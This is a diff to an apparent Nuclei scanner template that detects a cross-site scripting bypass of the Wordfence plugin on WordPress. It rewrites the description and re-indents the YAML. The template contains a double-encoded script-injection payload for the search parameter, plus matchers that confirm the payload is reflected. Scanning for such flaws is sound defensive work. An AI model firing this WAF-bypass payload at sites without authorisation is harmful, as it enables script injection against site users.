@@ -4,9 +4,9 @@ info:
   name: Wordpress Wordfence - Cross-Site Scripting
   author: hackergautam
   severity: medium
-  description: Wordpress Wordfence is vulnerable to cross-site scripting.
+  description: The Wordfence security plugin on this WordPress site has a weakness that allows malicious scripts (Cross-Site Scripting) to bypass its protection. This could compromise user data or website integrity. The IT team should update Wordfence immediately.
   reference:
-    - https://twitter.com/naglinagli/status/1382082473744564226
+  - https://twitter.com/naglinagli/status/1382082473744564226
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
     cvss-score: 5.4
@@ -16,23 +16,23 @@ info:
   tags: wordpress,wordfence,xss,bypass,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/?s=ax6zt%2522%253e%253cscript%253ealert%2528document.domain%2529%253c%252fscript%253ey6uu6"
+- method: GET
+  path:
+  - "{{BaseURL}}/?s=ax6zt%2522%253e%253cscript%253ealert%2528document.domain%2529%253c%252fscript%253ey6uu6"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        words:
-          - <script>alert(document.domain)</script>
-        part: body
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <script>alert(document.domain)</script>
+    part: body
 
-      - type: word
-        part: header
-        words:
-          - text/html
+  - type: word
+    part: header
+    words:
+    - text/html
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022009e4bc9299d4cc11a6d5e5426ec7e4384c1670868e8cd0f7d0be1326c3b407f8022100b72c73f9ba9d8d7944d4ab93b7fddec21c96149dd0e1f2eb3b8abc30968b3a37:922c64590222798bb761d5b6d8e72950
